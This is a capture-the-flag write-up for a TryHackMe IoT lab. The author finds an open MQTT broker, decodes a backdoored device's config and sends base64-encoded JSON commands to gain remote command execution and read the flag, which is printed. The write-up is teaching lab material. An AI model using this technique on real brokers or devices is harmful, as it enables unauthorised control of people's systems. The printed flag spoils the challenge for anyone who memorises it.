@@ -1,0 +1,177 @@
+Bugged
+
+John likes to live in a very Internet connected world. Maybe too connected...
+
+https://tryhackme.com/room/bugged
+
+## 30 min / Easy
+
+Machine IP: 10.113.151.32
+
+## Task 1:
+
+John was working on his smart home appliances when he noticed weird traffic going across the network. Can you help him figure out what these weird network communications are?
+
+---
+
+### 1. Initial Recon
+
+```
+nmap -sC -sV -p- 10.113.151.32
+```
+
+```
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+1883/tcp open  mqtt
+```
+
+Port **1883** indicates an **MQTT broker**, which is commonly used in IoT environments for lightweight messaging between devices.
+
+This aligns well with the scenario (smart home / IoT devices).
+
+---
+
+### 2. Interacting with MQTT
+
+To inspect the traffic, I connected to the broker using `mosquitto_sub` and subscribed to all topics:
+
+```
+mosquitto_sub -h 10.113.151.32 -t "#"
+```
+
+This allows listening to **all MQTT messages** being published on the broker.
+
+After some time, various IoT-related messages appeared (lights, thermostat, etc.), but one stood out, the only base64 encoded payload flying around:
+
+```
+Topic: yR3gPp0r8Y/AGlaMxmHJe/qV66JF5qmH/config
+Payload: eyJpZCI6ImNkZDFiMWMwLTFjNDAtNGIwZi04ZTIyLTYxYjM1NzU0OGI3ZCIs...
+```
+
+---
+
+### 3. Identifying Suspicious Data
+
+Decoding it:
+
+```
+echo 'eyJpZCI6ImNkZDFiMWMwLTFjNDAtNGIwZi04ZTIyLTYxYjM1NzU0OGI3ZCIs...' | base64 -d
+```
+
+Result:
+
+```json
+{
+  "id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d",
+  "registered_commands": ["HELP", "CMD", "SYS"],
+  "pub_topic": "U4vyqNlQtf/0vozmZaYLT/15H9TF6CHg/pub",
+  "sub_topic": "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub"
+}
+```
+
+---
+
+### 4. Understanding the Message
+
+This appears to be a **device configuration message**, likely for a compromised IoT device.
+
+Important fields:
+
+* `registered_commands` → supported commands (`HELP`, `CMD`, `SYS`)
+* `sub_topic` → where the device **receives commands**
+* `pub_topic` → where the device **sends responses**
+
+This suggests a **remote command execution channel over MQTT**.
+
+---
+
+### 5. Interacting with the Device
+
+To properly interact with the device, two terminals are needed:
+
+#### Terminal 1 – Listen for responses
+
+```
+mosquitto_sub -h 10.113.151.32 -t "#"
+```
+
+> Note: Subscribing to the exact topic was missing responses for me, so listening on `#` ensured all replies were captured.
+
+---
+
+#### Terminal 2 – Send commands
+
+Commands must be sent as **JSON**, not plain text.
+
+Example:
+
+```
+mosquitto_pub -h 10.113.151.32 -t "XD2rfR9Bez/GqMpRSEobh/TvLQehMg0E/sub" -m '{"command":"HELP"}'
+```
+
+An error message response gives insight on what's the expected message format. A JSON with `id`, `cmd` and `arg` fields encoded as base64.
+
+```
+{"id": "<backdoor id>", "cmd": "<command>", "arg": "<argument>"}
+```
+
+---
+
+### 6. Gaining Command Execution
+
+From the initial config messages we know the id of the backdoor - "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d". The `CMD` command should allow for a RCE.
+
+Trying available commands:
+
+```
+{"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "ls"}
+# encode to base64
+eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAibHMifQ==
+```
+
+This shows there is a `flag.txt` file in the current directory.
+
+---
+
+### 7. Retrieving the Flag
+
+Using command execution:
+
+```
+{"id": "cdd1b1c0-1c40-4b0f-8e22-61b357548b7d", "cmd": "CMD", "arg": "cat ./flag.txt"}
+# encoded to base64
+eyJpZCI6ICJjZGQxYjFjMC0xYzQwLTRiMGYtOGUyMi02MWIzNTc1NDhiN2QiLCAiY21kIjogIkNNRCIsICJhcmciOiAiY2F0IC4vZmxhZy50eHQifQ==
+```
+
+This returns the flag from the system.
+
+
+```
+eyJpZCI6ImNkZDFiMWMwLTFjNDAtNGIwZi04ZTIyLTYxYjM1NzU0OGI3ZCIsInJlc3BvbnNlIjoiZmxhZ3sxOGQ0NGZjMDcwN2FjOGRjOGJlNDViYjgzZGI1NDAxM31cbiJ9
+# decoded to 
+{"id":"cdd1b1c0-1c40-4b0f-8e22-61b357548b7d","response":"flag{18d44fc0707ac8dc8be45bb83db54013}\n"}
+```
+
+---
+
+### 8. Key Takeaways
+
+* MQTT brokers can expose sensitive communication if unauthenticated
+* Subscribing to `#` is a powerful technique for reconnaissance
+* Base64 encoding is commonly used in IoT messaging
+* Misconfigured MQTT can lead to **remote command execution**
+* Topic direction matters:
+
+  * publish → `sub_topic`
+  * subscribe → `pub_topic`
+* When things don’t work, always:
+
+  * broaden subscriptions (`#`)
+  * inspect message formats (JSON, encoding)
+
+---
+
+### Final Thought
+
+This challenge demonstrates how insecure IoT messaging can easily expose a **command-and-control channel**, leading to full system compromise with minimal effort.
